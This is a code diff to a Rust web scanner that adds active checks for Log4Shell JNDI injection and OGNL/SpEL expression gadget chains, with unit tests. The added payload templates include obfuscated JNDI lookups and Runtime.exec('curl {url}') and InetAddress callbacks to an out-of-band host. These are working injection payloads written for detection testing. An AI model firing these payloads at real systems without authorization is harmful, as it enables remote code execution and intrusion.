@@ -25,6 +25,7 @@ pub fn all_blind_checks() -> Vec<Box<dyn ActiveCheck>> {
         Box::new(BlindCmdInjection),
         Box::new(Log4ShellJndi),
     ];
+    checks.extend(gadget_checks());
     checks.extend(code_injection_checks());
     checks
 }
@@ -372,6 +373,22 @@ struct Log4ShellJndi;
 
 const JNDI_HEADERS: &[&str] = &["user-agent", "referer", "x-forwarded-for"];
 
+/// Log4Shell-style JNDI lookup expressions. Every variant resolves the
+/// callback domain through DNS if evaluated; the protocol prefix and lookup
+/// obfuscation vary so filters that only lowercase or match a single syntax
+/// do not hide evaluation.
+fn jndi_templates(domain: &str) -> Vec<String> {
+    vec![
+        format!("${{jndi:ldap://{domain}/a}}"),
+        format!("${{${{lower:j}}ndi:ldap://{domain}/a}}"),
+        format!("${{jndi:rmi://{domain}/a}}"),
+        format!("${{jndi:ldaps://{domain}/a}}"),
+        format!("${{jndi:dns://{domain}/a}}"),
+        format!("${{jndi:${{lower:l}}${{lower:d}}ap://{domain}/a}}"),
+        format!("${{${{env:VANE:-j}}ndi:ldap://{domain}/a}}"),
+    ]
+}
+
 impl ActiveCheck for Log4ShellJndi {
     fn id(&self) -> &'static str {
         "log4shell.jndi"
@@ -424,10 +441,7 @@ impl ActiveCheck for Log4ShellJndi {
                     &ip.name,
                     "A log message contained a JNDI lookup expression.".into(),
                 ));
-                for expression in [
-                    format!("${{jndi:ldap://{}/a}}", payload.domain),
-                    format!("${{${{lower:j}}ndi:ldap://{}/a}}", payload.domain),
-                ] {
+                for expression in jndi_templates(&payload.domain) {
                     let request =
                         ip.build_request(base, &crate::helpers::encode_splice(ip, &expression));
                     if let Ok(response) = ctx.http.send(request.clone()).await {
@@ -445,6 +459,132 @@ impl ActiveCheck for Log4ShellJndi {
                 self.issue_def_id(),
                 probes,
                 "A JNDI lookup expression was evaluated, producing a DNS/HTTP callback.",
+            )
+            .await
+        })
+    }
+}
+
+// ------------------------------------------- OGNL / SpEL gadget chains
+//
+// Arithmetic evaluation (A2 `el.expression`) proves an expression language is
+// interpreting input. These A3 checks go one step further: they inject
+// well-known Java object-graph gadgets that resolve a callback hostname or
+// make an HTTP request. A callback proves the evaluator reached Java classes
+// (Runtime / InetAddress / URL / JNDI), i.e. exploitation beyond evaluation.
+
+struct GadgetProbe {
+    check_id: &'static str,
+    issue_def_id: u32,
+    family: &'static str,
+    /// Templates with `{url}` (HTTP callback) and/or `{domain}` (DNS callback).
+    templates: &'static [&'static str],
+}
+
+const OGNL_GADGET: GadgetProbe = GadgetProbe {
+    check_id: "ognl.gadget",
+    issue_def_id: 1052448,
+    family: "OGNL",
+    templates: &[
+        "%{@java.net.InetAddress@getByName('{domain}')}",
+        "%{@java.lang.Runtime@getRuntime().exec('curl {url}')}",
+        "%{(#rt=@java.lang.Runtime@getRuntime()).(#rt.exec('curl {url}'))}",
+        "${@java.net.InetAddress@getByName('{domain}')}",
+    ],
+};
+
+const SPEL_GADGET: GadgetProbe = GadgetProbe {
+    check_id: "spel.gadget",
+    issue_def_id: 1052448,
+    family: "SpEL",
+    templates: &[
+        "${T(java.net.InetAddress).getByName('{domain}')}",
+        "${T(java.lang.Runtime).getRuntime().exec('curl {url}')}",
+        "#{T(java.net.InetAddress).getByName('{domain}')}",
+        "[[${T(java.lang.Runtime).getRuntime().exec('curl {url}')}]]",
+        "${new java.net.URL('{url}').openConnection().getInputStream()}",
+    ],
+};
+
+fn gadget_checks() -> Vec<Box<dyn ActiveCheck>> {
+    vec![
+        Box::new(GadgetCheck(&OGNL_GADGET)),
+        Box::new(GadgetCheck(&SPEL_GADGET)),
+    ]
+}
+
+struct GadgetCheck(&'static GadgetProbe);
+
+impl ActiveCheck for GadgetCheck {
+    fn id(&self) -> &str {
+        self.0.check_id
+    }
+    fn phase(&self) -> Phase {
+        Phase::A3
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        self.0.issue_def_id
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+
+            for ip in ctx.insertion_points {
+                // Whole-body blobs and path segments are not expression
+                // parameters; derived fields inside bodies are already points.
+                if matches!(
+                    ip.kind,
+                    InsertionKind::EntireBody | InsertionKind::UrlPathFilename
+                ) {
+                    continue;
+                }
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.0.issue_def_id,
+                    &ip.name,
+                    format!(
+                        "An injected {} expression evaluated a Java object-graph gadget.",
+                        self.0.family
+                    ),
+                ));
+                for template in self.0.templates {
+                    let value = template
+                        .replace("{url}", &payload.url)
+                        .replace("{domain}", &payload.domain);
+                    let request =
+                        ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
+                    if let Ok(response) = ctx.http.send(request.clone()).await {
+                        probes.push(Probe {
+                            id: payload.id.clone(),
+                            parameter: ip.name.clone(),
+                            exchange: HttpExchange::observed(request, response),
+                        });
+                    }
+                }
+            }
+
+            correlate(
+                ctx,
+                self.0.issue_def_id,
+                probes,
+                &format!(
+                    "An injected {} expression reached a Java gadget chain and made an outbound connection.",
+                    self.0.family
+                ),
             )
             .await
         })
@@ -632,6 +772,56 @@ mod tests {
             crate::helpers::encode_splice(&ip("url", "x"), "plain"),
             b"plain".to_vec()
         );
+    }
+
+    #[test]
+    fn gadget_checks_cover_ognl_and_spel_templates() {
+        let checks = gadget_checks();
+        assert_eq!(checks.len(), 2);
+        let ids: Vec<&str> = checks.iter().map(|c| c.id()).collect();
+        assert_eq!(ids, ["ognl.gadget", "spel.gadget"]);
+        for check in &checks {
+            assert_eq!(check.phase(), Phase::A3);
+            assert_eq!(check.scope(), CheckScope::Request);
+            assert!(check.uses_oast());
+            assert_eq!(check.issue_def_id(), 1052448);
+        }
+        for gadget in [&OGNL_GADGET, &SPEL_GADGET] {
+            assert!(
+                gadget
+                    .templates
+                    .iter()
+                    .all(|t| t.contains("{url}") || t.contains("{domain}")),
+                "{}: every template must carry a callback address",
+                gadget.check_id
+            );
+            assert!(gadget.templates.iter().any(|t| t.contains("InetAddress")));
+            assert!(gadget.templates.iter().any(|t| t.contains("Runtime")));
+        }
+        assert!(SPEL_GADGET.templates.iter().any(|t| t.contains("T(java.")));
+        assert!(OGNL_GADGET.templates.iter().any(|t| t.starts_with("%{")));
+    }
+
+    #[test]
+    fn jndi_templates_cover_schemes_and_obfuscations() {
+        let domain = "deadbeef0001.oast.vane.test";
+        let templates = jndi_templates(domain);
+        assert!(templates.len() >= 5);
+        for prefix in [
+            "${jndi:ldap://",
+            "${${lower:j}ndi:ldap://",
+            "${jndi:rmi://",
+            "${jndi:ldaps://",
+            "${jndi:dns://",
+            "${jndi:${lower:l}${lower:d}ap://",
+            "${${env:VANE:-j}ndi:ldap://",
+        ] {
+            assert!(
+                templates.iter().any(|t| t.starts_with(prefix)),
+                "missing JNDI template prefix {prefix}"
+            );
+        }
+        assert!(templates.iter().all(|t| t.contains(domain)));
     }
 
     #[test]
